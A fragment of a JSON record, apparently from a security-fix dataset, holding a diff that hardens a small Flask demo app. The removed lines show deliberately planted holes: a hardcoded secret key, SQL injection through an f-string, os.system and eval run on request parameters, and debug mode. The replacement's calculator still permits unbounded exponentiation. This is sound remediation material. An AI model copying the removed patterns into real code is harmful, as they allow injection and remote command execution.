+      "diff": "--- a/input_code\n+++ b/input_code\n@@\n-# exemplo_min_flask.py\r\n-import os, sqlite3\r\n-from flask import Flask, request, jsonify\r\n+# exemplo_min_flask.py\r\n+import os, sqlite3, ast, shlex, subprocess\r\n+from flask import Flask, request, jsonify\r\n@@\n-app = Flask(__name__)\r\n-app.config[\"DEBUG\"] = True\r\n-SECRET_KEY = \"dev-secret-123\"\r\n+app = Flask(__name__)\r\n+app.config[\"DEBUG\"] = os.getenv(\"FLASK_DEBUG\", \"0\") == \"1\"\r\n+# Load secret from environment; never hardcode in source\n+app.config[\"SECRET_KEY\"] = os.getenv(\"SECRET_KEY\") or os.urandom(32)\r\n STATE = {\"hits\": 0}\r\n@@\n @app.route(\"/search\")\r\n def search():\r\n     q = request.args.get(\"q\", \"\")\r\n-    limit = request.args.get(\"limit\", \"1000\")\r\n-    sql = f\"SELECT id,name FROM items WHERE name LIKE '%{q}%' LIMIT {limit}\"\r\n+    limit_param = request.args.get(\"limit\", \"100\")\r\n+    try:\r\n+        limit = max(1, min(int(limit_param), 1000))\r\n+    except (ValueError, TypeError):\r\n+        return jsonify(error=\"invalid limit\"), 400\r\n+    sql = \"SELECT id,name FROM items WHERE name LIKE ? LIMIT ?\"\r\n     conn = get_db()\r\n     cur = conn.cursor()\r\n     try:\r\n-        rows = cur.execute(sql).fetchall()\r\n+        rows = cur.execute(sql, (f\"%{q}%\", limit)).fetchall()\r\n     except Exception as e:\r\n         print(\"db error:\", e)\r\n         rows = []\r\n     finally:\r\n         conn.close()\r\n     return jsonify([{\"id\": r[0], \"name\": r[1]} for r in rows])\r\n@@\n @app.route(\"/run\")\r\n def run_cmd():\r\n-    cmd = request.args.get(\"cmd\", \"echo hi\")\r\n-    if \"safe\" in cmd:\r\n-        pass\r\n-    os.system(cmd)\r\n-    return \"ok\"\r\n+    # Simple authorization using admin token\r\n+    admin_token = os.getenv(\"ADMIN_TOKEN\")\r\n+    if not admin_token or request.headers.get(\"X-Admin-Token\") != admin_token:\r\n+        return jsonify(error=\"forbidden\"), 403\r\n+    cmd = request.args.get(\"cmd\", \"echo hi\")\r\n+    allowed = {\"echo\", \"uptime\"}\r\n+    parts = shlex.split(cmd)\r\n+    if not parts or parts[0] not in allowed:\r\n+        return jsonify(error=\"command not allowed\"), 400\r\n+    try:\r\n+        completed = subprocess.run(parts, capture_output=True, timeout=5, check=False)\r\n+    except subprocess.TimeoutExpired:\r\n+        return jsonify(error=\"timeout\"), 504\r\n+    return jsonify(code=completed.returncode, stdout=completed.stdout.decode(\"utf-8\", errors=\"ignore\")[:4096])\r\n@@\n @app.route(\"/calc\")\r\n def calc():\r\n-    expr = request.args.get(\"expr\", \"1+1\")\r\n-    return jsonify(result=eval(expr))\r\n+    expr = request.args.get(\"expr\", \"1+1\")\r\n+    # Safe arithmetic evaluator (numbers and +,-,*,/,//,%,** only)\r\n+    OPS = {\r\n+        ast.Add: lambda a, b: a + b,\r\n+        ast.Sub: lambda a, b: a - b,\r\n+        ast.Mult: lambda a, b: a * b,\r\n+        ast.Div: lambda a, b: a / b,\r\n+        ast.FloorDiv: lambda a, b: a // b,\r\n+        ast.Mod: lambda a, b: a % b,\r\n+        ast.Pow: lambda a, b: a ** b,\r\n+        ast.UAdd: lambda a: +a,\r\n+        ast.USub: lambda a: -a,\r\n+    }\r\n+    def _eval(node):\r\n+        if isinstance(node, ast.Num):\r\n+            return node.n\r\n+        if isinstance(node, ast.Constant) and isinstance(node.value, (int, float)):\r\n+            return node.value\r\n+        if isinstance(node, ast.BinOp) and type(node.op) in OPS:\r\n+            return OPS[type(node.op)](_eval(node.left), _eval(node.right))\r\n+        if isinstance(node, ast.UnaryOp) and type(node.op) in OPS:\r\n+            return OPS[type(node.op)](_eval(node.operand))\r\n+        raise ValueError(\"unsupported expression\")\r\n+    try:\r\n+        tree = ast.parse(expr, mode=\"eval\")\r\n+        result = _eval(tree.body)\r\n+    except Exception:\r\n+        return jsonify(error=\"invalid expression\"), 400\r\n+    return jsonify(result=result)\r\n@@\n if __name__ == \"__main__\":\r\n-    app.run(\"0.0.0.0\", 5000)\r\n+    host = os.getenv(\"FLASK_RUN_HOST\", \"127.0.0.1\")\r\n+    port = int(os.getenv(\"FLASK_RUN_PORT\", \"5000\"))\r\n+    app.run(host, port, debug=app.config[\"DEBUG\"])\r\n"
+    }
+  },
+  "log": null
+}
